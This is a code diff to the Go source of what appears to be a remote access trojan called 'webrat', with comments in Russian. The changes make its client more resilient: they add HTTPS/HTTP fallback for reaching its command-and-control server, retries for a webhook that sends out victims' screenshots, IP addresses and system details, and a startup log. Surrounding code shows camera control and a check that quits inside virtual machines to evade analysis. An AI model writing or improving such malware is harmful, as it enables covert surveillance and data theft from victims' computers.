@@ -101,6 +101,7 @@ var (
 	idMu        sync.RWMutex
 	agentID     string
 	streamOn    atomic.Bool
+	activeC2    atomic.Value
 
 	camMu  sync.Mutex
 	camCmd *exec.Cmd
@@ -183,42 +184,92 @@ func machineID() string {
 
 // ---- http ----
 
+func netLog(msg string) {
+	dir := filepath.Join(os.TempDir(), "webrat")
+	if os.MkdirAll(dir, 0o755) != nil {
+		return
+	}
+	p := filepath.Join(dir, "net.log")
+	if st, err := os.Stat(p); err == nil && st.Size() > 262144 {
+		os.Remove(p)
+	}
+	f, err := os.OpenFile(p, os.O_CREATE|os.O_WRONLY|os.O_APPEND, 0o644)
+	if err != nil {
+		return
+	}
+	defer f.Close()
+	fmt.Fprintf(f, "%s %s\n", time.Now().Format("2006-01-02 15:04:05"), msg)
+}
+
+// https первым, http запасным: битый сертификат или закрытый 443
+// больше не убивают клиента, он просто уходит на второй адрес
+func c2Bases() []string {
+	base := strings.TrimRight(c2, "/")
+	list := []string{base}
+	if strings.HasPrefix(base, "https://") {
+		list = append(list, "http://"+strings.TrimPrefix(base, "https://"))
+	} else {
+		list = append(list, "https://"+strings.TrimPrefix(base, "http://"))
+	}
+	if v, ok := activeC2.Load().(string); ok && v != "" {
+		for i, u := range list {
+			if u == v {
+				list[0], list[i] = list[i], list[0]
+				break
+			}
+		}
+	}
+	return list
+}
+
 func post(p string, body any) (*http.Response, []byte, error) {
 	b, err := json.Marshal(body)
 	if err != nil {
 		return nil, nil, err
 	}
-	req, err := http.NewRequest("POST", c2+p, bytes.NewReader(b))
-	if err != nil {
-		return nil, nil, err
+	var lastErr error
+	for _, base := range c2Bases() {
+		req, err := http.NewRequest("POST", base+p, bytes.NewReader(b))
+		if err != nil {
+			return nil, nil, err
+		}
+		req.Header.Set("content-type", "application/json")
+		req.Header.Set("x-key", key)
+		res, err := httpc.Do(req)
+		if err != nil {
+			lastErr = err
+			netLog("POST " + base + p + " -> " + err.Error())
+			continue
+		}
+		data, _ := io.ReadAll(res.Body)
+		res.Body.Close()
+		activeC2.Store(base)
+		return res, data, nil
 	}
-	req.Header.Set("content-type", "application/json")
-	req.Header.Set("x-key", key)
-	res, err := httpc.Do(req)
-	if err != nil {
-		return nil, nil, err
-	}
-	defer res.Body.Close()
-	data, _ := io.ReadAll(res.Body)
-	return res, data, nil
+	return nil, nil, lastErr
 }
 
 func postRaw(p string, data []byte, hdr map[string]string) {
 	if len(data) == 0 {
 		return
 	}
-	req, err := http.NewRequest("POST", c2+p, bytes.NewReader(data))
-	if err != nil {
-		return
-	}
-	req.Header.Set("content-type", "application/octet-stream")
-	req.Header.Set("x-key", key)
-	for k, v := range hdr {
-		req.Header.Set(k, v)
-	}
-	res, err := httpc.Do(req)
-	if err == nil {
-		res.Body.Close()
+	for _, base := range c2Bases() {
+		req, err := http.NewRequest("POST", base+p, bytes.NewReader(data))
+		if err != nil {
+			return
+		}
+		req.Header.Set("content-type", "application/octet-stream")
+		req.Header.Set("x-key", key)
+		for k, v := range hdr {
+			req.Header.Set(k, v)
+		}
+		res, err := httpc.Do(req)
+		if err == nil {
+			res.Body.Close()
+			activeC2.Store(base)
+			return
+		}
+		netLog("RAW " + base + p + " -> " + err.Error())
 	}
 }
 
@@ -1052,22 +1103,42 @@ func hookFields(ip string) []map[string]any {
 	}
 }
 
-func hookSend(body any) {
-	if webhook == "" {
+// 3 попытки: 429 и 5xx лечатся повтором, 404 (вебхук удалён) — сразу выход
+func hookDo(body []byte, contentType string) {
+	url := strings.TrimSpace(webhook)
+	if url == "" {
 		return
 	}
+	for i := 0; i < 3; i++ {
+		req, err := http.NewRequest("POST", url, bytes.NewReader(body))
+		if err != nil {
+			return
+		}
+		req.Header.Set("content-type", contentType)
+		res, err := httpc.Do(req)
+		if err == nil {
+			code := res.StatusCode
+			res.Body.Close()
+			if code < 300 {
+				return
+			}
+			netLog(fmt.Sprintf("webhook http %d", code))
+			if code >= 400 && code < 500 && code != 429 {
+				return
+			}
+		} else {
+			netLog("webhook: " + err.Error())
+		}
+		time.Sleep(time.Duration(i+1) * 3 * time.Second)
+	}
+}
+
+func hookSend(body any) {
 	b, err := json.Marshal(body)
 	if err != nil {
 		return
 	}
-	req, err := http.NewRequest("POST", webhook, bytes.NewReader(b))
-	if err != nil {
-		return
-	}
-	req.Header.Set("content-type", "application/json")
-	if res, err := httpc.Do(req); err == nil {
-		res.Body.Close()
-	}
+	hookDo(b, "application/json")
 }
 
 func hook(kind, ip string) {
@@ -1089,7 +1160,7 @@ func hook(kind, ip string) {
 }
 
 func hookShot(ip string) {
-	if webhook == "" {
+	if strings.TrimSpace(webhook) == "" {
 		return
 	}
 	buf, err := grab(1)
@@ -1112,18 +1183,11 @@ func hookShot(ip string) {
 	}
 	mw.Close()
 
-	req, err := http.NewRequest("POST", webhook, &body)
-	if err != nil {
-		return
-	}
-	req.Header.Set("content-type", mw.FormDataContentType())
-	if res, err := httpc.Do(req); err == nil {
-		res.Body.Close()
-	}
+	hookDo(body.Bytes(), mw.FormDataContentType())
 }
 
 func hookSys(ip string) {
-	if webhook == "" {
+	if strings.TrimSpace(webhook) == "" {
 		return
 	}
 	var ms memStatus
@@ -1168,7 +1232,7 @@ func firstRun() bool {
 }
 
 func announce(ip string) {
-	if webhook == "" {
+	if strings.TrimSpace(webhook) == "" {
 		return
 	}
 	if newconn == "1" && firstRun() {
@@ -1864,6 +1928,8 @@ func main() {
 			skipVM = true
 		}
 	}
+
+	netLog("старт, c2=" + c2 + ", build=" + build)
 
 	if vm == "1" && !skipVM && vmHit() {
 		return
